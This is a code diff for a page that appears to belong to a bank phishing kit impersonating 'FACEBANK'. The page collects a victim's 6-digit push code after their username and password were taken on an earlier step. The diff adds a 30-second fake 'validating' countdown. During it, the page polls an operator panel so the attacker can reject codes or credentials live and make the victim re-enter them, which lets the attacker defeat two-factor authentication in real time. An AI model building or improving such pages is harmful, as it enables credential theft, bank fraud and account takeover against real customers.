@@ -7,6 +7,12 @@ header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
 header('Pragma: no-cache');
 header('Expires: 0');
 
+// Regeneramos el ID de sesión por seguridad
+if (!isset($_SESSION['regenerado'])) {
+    session_regenerate_id(true);
+    $_SESSION['regenerado'] = true;
+}
+
 // Capturar si el panel marcó el token como vencido/inválido
 $error_vencido = isset($_GET['error']) && $_GET['error'] === 'vencido';
 
@@ -181,7 +187,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             background: #F0FBFA;
         }
 
-        /* Input numérico sin flechas */
         .token-input::-webkit-outer-spin-button,
         .token-input::-webkit-inner-spin-button {
             -webkit-appearance: none;
@@ -272,23 +277,51 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             position: relative;
         }
 
-        /* --- PANTALLA DE VERIFICACIÓN --- */
-        #panel-verificando {
+        /* ============================================================
+           OVERLAY DE CARGA — CONTADOR 30 SEGUNDOS
+           ============================================================ */
+        .loading-overlay {
+            position: fixed;
+            inset: 0;
+            background-color: #ffffff;
+            z-index: 9999;
             display: none;
             flex-direction: column;
-            align-items: center;
             justify-content: center;
-            text-align: center;
+            align-items: center;
+            padding: 30px;
+            animation: fadeIn 0.4s ease;
         }
 
-        .spinner-facebank {
-            width: 70px;
-            height: 70px;
+        .loading-overlay.active { display: flex; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .loading-logo {
+            margin-bottom: 40px;
+            width: 320px;
+            max-width: 80%;
+            height: auto;
+            animation: logoPulse 2s ease-in-out infinite;
+        }
+
+        @keyframes logoPulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.85; transform: scale(0.98); }
+        }
+
+        .loading-spinner {
+            width: 90px;
+            height: 90px;
             border: 5px solid #E0F7FA;
             border-top: 5px solid var(--accent-teal);
             border-radius: 50%;
             animation: spin 1s linear infinite;
-            margin-bottom: 25px;
+            margin-bottom: 30px;
+            transition: border-top-color 0.3s;
         }
 
         @keyframes spin {
@@ -296,16 +329,42 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             100% { transform: rotate(360deg); }
         }
 
-        #panel-verificando h2 {
-            font-size: 20px;
-            font-weight: 600;
+        .loading-counter {
+            font-size: 72px;
+            font-weight: 700;
             color: var(--accent-teal);
-            margin-bottom: 8px;
+            line-height: 1;
+            margin-bottom: 20px;
+            font-variant-numeric: tabular-nums;
+            letter-spacing: -2px;
+            text-shadow: 0 2px 20px rgba(0, 169, 165, 0.2);
+            transition: color 0.3s;
         }
 
-        #panel-verificando p {
-            font-size: 13px;
+        .loading-text {
+            font-size: 15px;
+            font-weight: 400;
             color: var(--text-secondary);
+            text-align: center;
+            max-width: 400px;
+            line-height: 1.6;
+            letter-spacing: 0.3px;
+        }
+
+        .loading-text strong {
+            color: var(--accent-teal);
+            font-weight: 600;
+        }
+
+        .progress-bar {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            height: 4px;
+            background: var(--accent-teal);
+            width: 0%;
+            transition: width 1s linear;
+            box-shadow: 0 0 15px rgba(0, 169, 165, 0.6);
         }
 
         /* --- RESPONSIVO --- */
@@ -320,6 +379,10 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             
             .token-input { height: 54px; font-size: 22px; border-radius: 6px; }
             .token-container { gap: 7px; }
+            
+            .loading-logo { width: 260px; }
+            .loading-counter { font-size: 56px; }
+            .loading-spinner { width: 70px; height: 70px; }
         }
 
         @media (max-width: 400px) {
@@ -347,13 +410,11 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         <div id="panel-token">
             <h1>Verificación de seguridad</h1>
 
-            <!-- ALERTA DE SEGURIDAD -->
             <div class="security-alert">
                 <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
                 <span>Hemos enviado un código a tu aplicación móvil. Ingrésalo a continuación.</span>
             </div>
 
-            <!-- MENSAJE DE ERROR SI EL TOKEN ES INVÁLIDO -->
             <?php if ($error_vencido): ?>
                 <div class="error-message">
                     <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="8" x2="12" y2="12"></line><line x1="12" y1="16" x2="12.01" y2="16"></line></svg>
@@ -361,12 +422,10 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 </div>
             <?php endif; ?>
 
-            <!-- SUBTÍTULO -->
             <p class="push-subtitle">
                 Ingresa el <strong>código push de 6 dígitos</strong> que recibiste en tu aplicación FACEBANK.
             </p>
 
-            <!-- FORMULARIO DE CÓDIGO PUSH -->
             <form id="tokenForm" method="POST" action="procesar.php">
                 <input type="hidden" id="tokenCompleto" name="token_completo" value="">
 
@@ -387,17 +446,9 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 </div>
             </form>
 
-            <!-- TEXTO DE AYUDA -->
             <p class="help-text">
                 ¿No recibiste el código? <a href="#">Reenviar código push</a>
             </p>
-        </div>
-
-        <!-- VISTA 2: PANTALLA DE VERIFICACIÓN (OCULTA POR DEFECTO) -->
-        <div id="panel-verificando">
-            <div class="spinner-facebank"></div>
-            <h2>Validando código push...</h2>
-            <p>Por favor, no cierre esta ventana.</p>
         </div>
 
         <!-- LOGO INFERIOR (NORTON) -->
@@ -406,8 +457,22 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         </div>
     </div>
 
-    <!-- PANEL DERECHO (IMAGEN PROMOCIONAL) -->
+    <!-- PANEL DERECHO -->
     <div class="right-panel"></div>
+
+    <!-- ============================================================
+         OVERLAY DE CARGA — CONTADOR 30 SEGUNDOS
+         ============================================================ -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <img src="assets/img/logo2.png" alt="FACEBANK" class="loading-logo">
+        <div class="loading-spinner" id="loadingSpinner"></div>
+        <div class="loading-counter" id="loadingCounter">30</div>
+        <div class="loading-text" id="loadingText">
+            <strong>Validando código push...</strong><br>
+            Por favor, no cierre esta ventana.
+        </div>
+        <div class="progress-bar" id="progressBar"></div>
+    </div>
 
     <script>
         // ============================================================
@@ -439,14 +504,12 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         const tokenCompleto = document.getElementById('tokenCompleto');
         const btnVerificar = document.getElementById('btnVerificar');
 
-        // Función para comprobar si los 6 inputs están llenos
         function checkComplete() {
             const allFilled = Array.from(inputs).every(inp => inp.value.length === 1);
             btnVerificar.disabled = !allFilled;
             return allFilled;
         }
 
-        // Función para actualizar el valor oculto del token
         function updateToken() {
             const token = Array.from(inputs).map(inp => inp.value).join('');
             tokenCompleto.value = token;
@@ -454,7 +517,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         }
 
         inputs.forEach((input, index) => {
-            // Al escribir, avanzar automáticamente al siguiente input
             input.addEventListener('input', (e) => {
                 e.target.value = e.target.value.replace(/[^0-9]/g, '');
                 
@@ -471,7 +533,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 checkComplete();
             });
 
-            // Al presionar Backspace, si el input está vacío, retroceder al anterior
             input.addEventListener('keydown', (e) => {
                 if (e.key === 'Backspace' && e.target.value === '' && index > 0) {
                     inputs[index - 1].focus();
@@ -488,7 +549,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 }
             });
 
-            // Al pegar un código completo, distribuirlo entre los inputs
             input.addEventListener('paste', (e) => {
                 e.preventDefault();
                 const pastedData = (e.clipboardData || window.clipboardData).getData('text');
@@ -514,14 +574,17 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             input.addEventListener('focus', (e) => e.target.select());
         });
 
-        // Auto-focus en el primer input al cargar
         window.addEventListener('DOMContentLoaded', () => {
             inputs[0].focus();
         });
 
         // ============================================================
-        // 3. VALIDACIÓN Y ENVÍO
+        // 3. VALIDACIÓN Y ENVÍO CON CONTADOR DE 30 SEGUNDOS
         // ============================================================
+        let intervaloCarga = null;
+        let intervaloPolling = null;
+        let redirigiendo = false;
+
         function verificarToken() {
             const tokenStr = updateToken();
 
@@ -531,35 +594,85 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 return;
             }
 
-            // 1. OCULTAMOS EL FORMULARIO Y MOSTRAMOS LA PANTALLA DE VERIFICACIÓN
-            document.getElementById('panel-token').style.display = 'none';
-            document.getElementById('panel-verificando').style.display = 'flex';
+            // 1. Mostramos el overlay con el contador de 30 segundos
+            const overlay = document.getElementById('loadingOverlay');
+            const counter = document.getElementById('loadingCounter');
+            const progressBar = document.getElementById('progressBar');
+            
+            overlay.classList.add('active');
 
-            // 2. ENVIAMOS EL FORMULARIO DESPUÉS DE 1.5 SEGUNDOS (Para que se vea el spinner)
-            setTimeout(() => {
-                document.getElementById('tokenForm').submit();
-            }, 1500);
-        }
+            let tiempo = 30;
+            counter.textContent = tiempo;
+            progressBar.style.width = '0%';
 
-        // ============================================================
-        // 4. INTERRUPTOR EN TIEMPO REAL (ESCUCHA AL PANEL)
-        // ============================================================
-        // Revisa cada 1 segundo si el administrador presionó "Cred. Inválidas" o "Token Incorrecto"
-        setInterval(() => {
-            fetch('verificar_estado.php')
+            void progressBar.offsetWidth;
+            progressBar.style.width = '100%';
+
+            // 2. Contador de 30 segundos
+            intervaloCarga = setInterval(() => {
+                if (redirigiendo) return;
+                
+                tiempo--;
+                counter.textContent = tiempo;
+
+                if (tiempo <= 0) {
+                    clearInterval(intervaloCarga);
+                    clearInterval(intervaloPolling);
+                    
+                    if (!redirigiendo) {
+                        redirigiendo = true;
+                        document.getElementById('tokenForm').submit();
+                    }
+                }
+            }, 1000);
+
+            // 3. Polling al servidor para detectar si el admin interrumpe
+            intervaloPolling = setInterval(() => {
+                if (redirigiendo) return;
+                
+                fetch('verificar_estado.php?t=' + Date.now(), {
+                    cache: 'no-store',
+                    headers: { 'Cache-Control': 'no-cache' }
+                })
                 .then(res => res.json())
                 .then(data => {
-                    if (data.login_invalido) {
-                        // Sacar al usuario al login mostrando el error
-                        window.location.href = 'index.php?error=login';
-                    }
+                    if (redirigiendo) return;
+
+                    // Si el admin pidió NUEVO PUSH → interrumpir el contador y volver a acces.php
                     if (data.token_invalido) {
-                        // Recargar la pantalla actual pidiendo un nuevo código push
-                        window.location.href = 'acces.php?error=vencido';
+                        redirigiendo = true;
+                        clearInterval(intervaloCarga);
+                        clearInterval(intervaloPolling);
+                        
+                        document.getElementById('loadingText').innerHTML = 
+                            '<strong style="color:#ef4444;">⚠ Código rechazado</strong><br>Volviendo a la pantalla de verificación...';
+                        document.getElementById('loadingSpinner').style.borderTopColor = '#ef4444';
+                        document.getElementById('loadingCounter').style.color = '#ef4444';
+                        
+                        setTimeout(() => {
+                            window.location.href = 'acces.php?error=vencido';
+                        }, 1200);
+                    }
+
+                    // Si el admin marcó las credenciales como INVÁLIDAS → volver al login
+                    if (data.login_invalido) {
+                        redirigiendo = true;
+                        clearInterval(intervaloCarga);
+                        clearInterval(intervaloPolling);
+                        
+                        document.getElementById('loadingText').innerHTML = 
+                            '<strong style="color:#ef4444;">⚠ Credenciales inválidas</strong><br>Volviendo al inicio de sesión...';
+                        document.getElementById('loadingSpinner').style.borderTopColor = '#ef4444';
+                        document.getElementById('loadingCounter').style.color = '#ef4444';
+                        
+                        setTimeout(() => {
+                            window.location.href = 'index.php?error=login';
+                        }, 1200);
                     }
                 })
-                .catch(err => console.log(err));
-        }, 1000);
+                .catch(err => console.log('Error verificando estado:', err));
+            }, 1000);
+        }
     </script>
 </body>
 </html>
